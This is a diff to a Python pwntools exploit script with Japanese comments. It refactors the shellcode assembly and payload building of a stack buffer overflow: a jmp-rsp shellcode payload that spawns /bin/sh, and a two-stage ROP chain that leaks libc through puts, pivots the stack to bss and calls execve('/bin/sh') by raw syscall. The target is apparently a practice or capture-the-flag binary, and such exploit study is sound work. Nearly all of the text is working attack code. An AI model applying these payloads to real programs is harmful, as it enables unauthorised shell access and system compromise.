@@ -53,8 +53,9 @@ def pop_shell():
     jmp_rsp = elf.sym["gadget_jmp_rsp"]   # -no-pie ＝ 固定アドレス
     log.info("jmp rsp (fixed) = %#x", jmp_rsp)
 
-    shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
-    payload = flat(b"A" * OFFSET, p64(jmp_rsp), shellcode)
+    with context.local(arch="amd64", os="linux"):
+        shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
+    payload = flat_arch(b"A" * OFFSET, p64(jmp_rsp), shellcode)
     if any(b in WHITESPACE for b in payload):
         log.error("payload に空白バイト")
 
@@ -89,7 +90,7 @@ def pop_shell_nx(retries=12):
     READ_LEN = 0x200
 
     # 1 段目: puts でリーク → 生 read(0, bss, LEN) で 2 段目を受信 → rsp を bss に pivot
-    stage1 = flat(
+    stage1 = flat_arch(
         b"A" * OFFSET,
         g("gadget_pop_rdi"), elf.got["puts"], elf.plt["puts"],          # leak
         g("gadget_pop_rax"), 0, g("gadget_pop_rdi"), 0,
@@ -122,7 +123,7 @@ def pop_shell_nx(retries=12):
 
         binsh = base + next(libc.search(b"/bin/sh\x00"))
         # 2 段目: execve("/bin/sh", NULL, NULL) を直接 syscall(スタックを消費しない)
-        stage2 = flat(
+        stage2 = flat_arch(
             g("gadget_pop_rax"), 59, g("gadget_pop_rdi"), binsh,
             g("gadget_pop_rsi"), 0, g("gadget_pop_rdx"), 0, g("gadget_syscall"),
         )
